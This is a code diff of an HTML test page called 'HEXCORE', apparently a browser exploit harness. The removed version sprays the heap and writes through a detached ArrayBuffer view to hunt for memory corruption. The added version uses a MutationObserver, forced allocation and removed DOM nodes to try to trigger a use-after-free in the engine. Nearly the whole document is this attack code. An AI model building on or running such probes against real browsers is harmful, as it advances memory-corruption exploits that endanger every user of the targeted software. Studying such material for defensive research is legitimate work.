@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 3.1 — OOM Exhaustion</title>
+<title>HEXCORE 4.0 — GC Lifetime Corruptor</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -16,10 +16,10 @@ th{color:#969fba}
 </style>
 </head>
 <body>
-<h1>HEXCORE 3.1 — OOM Exhaustion</h1>
-<p>Aggressively exhausts the heap and forces GC cycles during stale writes.</p>
+<h1>HEXCORE 4.0 — GC Lifetime Corruptor</h1>
+<p>Targets JS/C++ lifetime boundaries by forcing GC during DOM mutation events.</p>
 
-<button id="run">EXECUTE EXHAUSTION</button>
+<button id="run">EXECUTE LIFETIME CORRUPTION</button>
 
 <div class="card">
 <h3>Probe Results</h3>
@@ -47,85 +47,88 @@ function rec(name, status, val) {
   tbody.appendChild(tr);
 }
 
-async function runExhaustion() {
+async function runLifetimeCorruption() {
   $("results").innerHTML = "";
-  log("Starting OOM exhaustion...");
+  log("Starting GC lifetime corruption...");
 
-  const buffer = new ArrayBuffer(64);
-  const view = new Uint32Array(buffer);
-  view[0] = 0x41414141;
+  let leakedNodes = [];
+  let observer;
 
-  const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
-  const worker = new Worker(URL.createObjectURL(workerBlob));
-
-  await new Promise((resolve) => {
-    worker.onmessage = () => {
-      worker.terminate();
-      resolve();
-    };
-    worker.postMessage(buffer, [buffer]);
-    setTimeout(() => { worker.terminate(); resolve(); }, 1000);
-  });
-
-  let isDetached = false;
   try {
-    if (view.length === 0) isDetached = true;
-  } catch(e) {
-    isDetached = true;
-  }
-  
-  if (!isDetached) {
-     rec("1. Detach Verification", "PASS", "Not detached.");
-     return;
-  }
-
-  rec("1. Detach Verification", "WARN", "Writable.");
-
-  log("Starting massive allocation loop...");
-  let spray = [];
-  
-  try {
-    // Rapid allocation to force GC and exhaust heap
-    for (let i = 0; i < 100000; i++) {
-      let arr = new Array(1000);
-      arr.fill(0x11111111);
-      spray.push(arr);
-      
-      if (i % 10000 === 0) {
-         log(`Allocated ${i} arrays. Forcing stale write...`);
-         // Execute stale write during allocation pressure
-         view[0] = 0xffffffff; 
-         view[1] = 0xffffffff; 
+    // 1. Setup MutationObserver to intercept the exact moment of detachment
+    observer = new MutationObserver((mutations) => {
+      for (let m of mutations) {
+        if (m.removedNodes.length > 0) {
+          // Node was removed from DOM. Force a GC cycle immediately.
+          // We allocate a massive array to force the engine to run GC.
+          let forceGC = new Array(100000).fill(0x41414141);
+          
+          // Try to access the removed node, which C++ might have freed
+          for (let node of m.removedNodes) {
+            try {
+              let test = node.textContent;
+              let child = node.firstChild;
+              leakedNodes.push(node); // Hold reference
+            } catch(e) {
+              rec("UAF Trigger", "FAIL", "Exception on freed node: " + e.message);
+            }
+          }
+        }
       }
-    }
-  } catch(e) {
-    rec("2. Allocation Loop", "FAIL", "Crashed or OOM: " + e.message);
-    return;
-  }
+    });
 
-  rec("2. Allocation Loop", "PASS", "Survived 100,000 allocations.");
+    observer.observe(document.body, { childList: true, subtree: true });
+    rec("1. Observer Setup", "PASS", "MutationObserver active.");
 
-  log("Scanning for corruption...");
-  let found = false;
-  for (let i = 0; i < spray.length; i++) {
-    const item = spray[i];
-    if (Array.isArray(item)) {
-      if (item.length !== 1000) {
-        rec("3. Corruption Check", "FAIL", `Found corrupted Array at ${i}, length: ${item.length}`);
-        found = true;
+    // 2. The Loop
+    log("Creating and destroying nodes to stress lifetime...");
+    for (let i = 0; i < 5000; i++) {
+      // Create a complex DOM structure
+      let div = document.createElement("div");
+      let span = document.createElement("span");
+      let text = document.createTextNode("x".repeat(100));
+      
+      span.appendChild(text);
+      div.appendChild(span);
+      
+      // Attach to DOM
+      document.body.appendChild(div);
+      
+      // Save a JS reference to the inner span
+      let savedSpan = span; 
+      
+      // Remove the parent (div) from DOM. This detaches the span.
+      // The observer will fire, forcing GC, and try to access savedSpan.
+      div.remove();
+      
+      // Try to use savedSpan after GC has been forced
+      try {
+        savedSpan.textContent = "Y"; 
+        if (savedSpan.textContent !== "Y") throw Error("Corruption detected");
+      } catch(e) {
+        rec("2. UAF Check", "FAIL", `Crashed accessing detached node at iter ${i}: ${e.message}`);
         break;
       }
+      
+      // Drop references occasionally to allow real GC
+      if (i % 100 === 0) {
+        leakedNodes = [];
+        await new Promise(r => setTimeout(r, 0));
+      }
     }
+
+    rec("2. Loop Complete", "PASS", "Survived 5000 DOM lifetime mutations.");
+
+  } catch(e) {
+    rec("Fatal", "FAIL", String(e));
+  } finally {
+    if (observer) observer.disconnect();
   }
   
-  if (!found) {
-    rec("3. Corruption Check", "WARN", "No corruption found after exhaustion.");
-  }
-  
-  log("Exhaustion complete.");
+  log("Lifetime corruption probe complete.");
 }
 
-$("run").addEventListener("click", runExhaustion);
+$("run").addEventListener("click", runLifetimeCorruption);
 </script>
 </body>
 </html>
